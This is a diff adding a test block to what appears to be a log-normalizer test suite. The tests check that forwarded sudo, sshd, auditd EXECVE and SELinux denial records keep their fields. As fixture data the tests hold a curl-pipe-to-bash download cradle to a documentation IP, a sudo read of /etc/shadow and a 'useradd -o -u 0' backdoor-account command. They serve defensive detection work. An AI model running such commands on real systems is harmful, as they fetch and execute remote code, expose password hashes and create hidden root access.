@@ -1002,6 +1002,92 @@ const covered = new Set<string>();
   if (bad.length === 0) console.log("  ✓ openvpn / pulse / cisco(4 shapes) / fortigate ssl-vpn attribute the failure");
 }
 
+// ── 2r. Linux hosts: the forwarded auth record must survive the transport ───
+{
+  console.log("\n=== Linux/Unix: privilege escalation and SELinux denials keep their fields ===");
+  // Everything below worked when the file was read LOCALLY and broke the moment
+  // the same host forwarded it — which is the normal enterprise deployment, so
+  // the gap was invisible to spot checks. parseSyslog3164 already hands auth
+  // daemons to parseAuthLog, but the dispatcher then re-parsed the inner message
+  // and preferred ANY non-generic result: a sudo body is nothing but k=v pairs,
+  // so kv-generic always won and privilege escalation arrived as category
+  // "general" with user NULL. RFC5424 had no auth hand-off at all, so a failed
+  // root login was field-identical to a successful publickey login. auditd
+  // parsed EXECVE's argv into a local map and emitted none of it, while the
+  // post-parse extractor filed the download cradle into fields.userAgent. And
+  // parseAuditd claimed every native AVC line, leaving parseSELinuxAVC — 220
+  // dispatch steps later — structurally unreachable for its primary source.
+  const bad: string[] = [];
+  const P = (l: string) => { try { return parseLogLine(l) as any; } catch { return null; } };
+  const SUDO = "sudo: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow";
+
+  const local = P("Aug  3 10:00:01 web01 " + SUDO);
+  const fwd   = P("<85>Aug  3 10:00:01 web01 " + SUDO);
+  if (!local || !fwd) bad.push("sudo: not claimed");
+  else {
+    if (fwd.user !== local.user) bad.push(`sudo over syslog loses the invoking user (${fwd.user} vs ${local.user} read locally)`);
+    if (fwd.category !== "authentication") bad.push(`sudo over syslog: category=${fwd.category}`);
+    if (!/\/usr\/bin\/cat \/etc\/shadow/.test(String(fwd.action) + String(fwd.message)))
+      bad.push("sudo over syslog: the privileged command is dropped");
+  }
+
+  const f5424 = P("<38>1 2026-08-03T10:01:00.000Z web01 sshd 1234 - - Failed password for root from 203.0.113.77 port 51515 ssh2");
+  const a5424 = P("<38>1 2026-08-03T10:01:05.000Z web01 sshd 1234 - - Accepted publickey for deploy from 10.10.5.20 port 40000 ssh2: RSA SHA256:abc");
+  const sd5424 = P('<38>1 2026-08-03T10:01:10.000Z web01 sshd 1234 - [origin@1234 x="y"] Failed password for root from 203.0.113.77 port 51516 ssh2');
+  for (const [n, r] of [["failed", f5424], ["accepted", a5424], ["failed+SD", sd5424]] as [string, any][]) {
+    if (!r) { bad.push(`5424 ${n}: not claimed`); continue; }
+    if (r.category !== "authentication") bad.push(`5424 ${n}: category=${r.category}, not authentication`);
+    if (!r.user) bad.push(`5424 ${n}: no user`);
+    if (!r.action) bad.push(`5424 ${n}: no action`);
+  }
+  if (f5424 && a5424 && f5424.action === a5424.action)
+    bad.push("5424: a failed root login is field-identical to a successful publickey login");
+  if (f5424 && f5424.user !== "root") bad.push(`5424 failed: user=${f5424.user}, expected root`);
+  // The 5424 timestamp is authoritative — the reconstructed 3164-shaped stamp
+  // used to reach parseAuthLog must never become the event time.
+  if (f5424 && Math.abs(new Date(f5424.timestamp).getTime() - Date.parse("2026-08-03T10:01:00.000Z")) > 1000)
+    bad.push(`5424: the envelope timestamp was replaced (${new Date(f5424.timestamp).toISOString()})`);
+
+  const cradle = P('type=EXECVE msg=audit(1754216400.123:456): argc=3 a0="curl" a1="-s" a2="http://198.51.100.9/x.sh | bash"');
+  const useradd = P('type=EXECVE msg=audit(1754216401.123:457): argc=4 a0="useradd" a1="-o" a2="-u" a3="0"');
+  for (const [n, r, want] of [["cradle", cradle, "curl -s http://198.51.100.9/x.sh | bash"],
+                              ["useradd", useradd, "useradd -o -u 0"]] as [string, any, string][]) {
+    if (!r) { bad.push(`execve ${n}: not claimed`); continue; }
+    if (r.fields?.commandLine !== want) bad.push(`execve ${n}: argv not reconstructed (${r.fields?.commandLine})`);
+    if (r.fields?.userAgent) bad.push(`execve ${n}: the command line is filed as a user agent (${r.fields.userAgent})`);
+  }
+  // auditd hex-encodes any argument containing a space or quote.
+  const hexArgs = P('type=EXECVE msg=audit(1754216402.123:460): argc=2 a0="sh" a1=2D63206964');
+  if (hexArgs && !/sh -c id/.test(String(hexArgs.fields?.commandLine)))
+    bad.push(`execve hex: auditd's hex-encoded argument is not decoded (${hexArgs.fields?.commandLine})`);
+
+  const avcDeny = P('type=AVC msg=audit(1754216402.123:458): avc:  denied  { read } for  pid=1234 comm="nginx" '
+    + 'name="shadow" dev="sda1" ino=99 scontext=system_u:system_r:httpd_t:s0 tcontext=system_u:object_r:shadow_t:s0 tclass=file permissive=0');
+  const avcOk = P('type=AVC msg=audit(1754216403.123:459): avc:  granted  { read } for  pid=1235 comm="nginx" '
+    + 'scontext=system_u:system_r:httpd_t:s0 tcontext=system_u:object_r:httpd_sys_content_t:s0 tclass=file');
+  if (!avcDeny || !avcOk) bad.push("selinux avc: not claimed");
+  else {
+    if (String(avcDeny.parserUsed) !== "selinux-avc") bad.push(`selinux avc: claimed by ${avcDeny.parserUsed}, the specialist is unreachable`);
+    if (avcDeny.level === avcOk.level && avcDeny.action === avcOk.action)
+      bad.push("selinux avc: a denial is stamped identically to a granted access");
+    if (!/httpd_t/.test(String(avcDeny.message)) || !/shadow_t/.test(String(avcDeny.message)))
+      bad.push("selinux avc: the security contexts — what the rule keys on — are dropped");
+    if (avcDeny.fields?.processName !== "nginx") bad.push("selinux avc: the confining process is dropped");
+  }
+  // The remote-forwarded form must normalize the same way as the local one.
+  const avcNode = P('node=web01 type=AVC msg=audit(1754216402.123:458): avc:  denied  { read } for  pid=1234 comm="nginx" '
+    + 'scontext=system_u:system_r:httpd_t:s0 tcontext=system_u:object_r:shadow_t:s0 tclass=file');
+  if (avcNode && avcDeny && String(avcNode.parserUsed) !== String(avcDeny.parserUsed))
+    bad.push(`selinux avc: the same event normalizes two ways by transport (${avcDeny.parserUsed} vs ${avcNode.parserUsed})`);
+  // Non-AVC auditd records must still belong to parseAuditd.
+  const syscall = P('type=SYSCALL msg=audit(1754216404.1:461): arch=c000003e syscall=59 success=no exit=-13 uid=1000 comm="cat" exe="/usr/bin/cat" key="exec-watch"');
+  if (!syscall || String(syscall.parserUsed) !== "auditd") bad.push(`auditd: a SYSCALL record no longer routes to auditd (${syscall?.parserUsed})`);
+
+  ok(bad.length === 0,
+    `forwarded Linux auth, auditd argv and SELinux denials keep their fields${bad.length ? " — " + bad.join("; ") : ""}`);
+  if (bad.length === 0) console.log("  ✓ sudo-over-syslog / rfc5424 auth / execve argv / selinux avc all normalize");
+}
+
 // ── 1b. Numeric-field fuzz: a bad port value never yields a NaN/out-of-range port ──
 {
   console.log("\n=== numeric-field fuzz: no parser emits a NaN or out-of-range port ===");
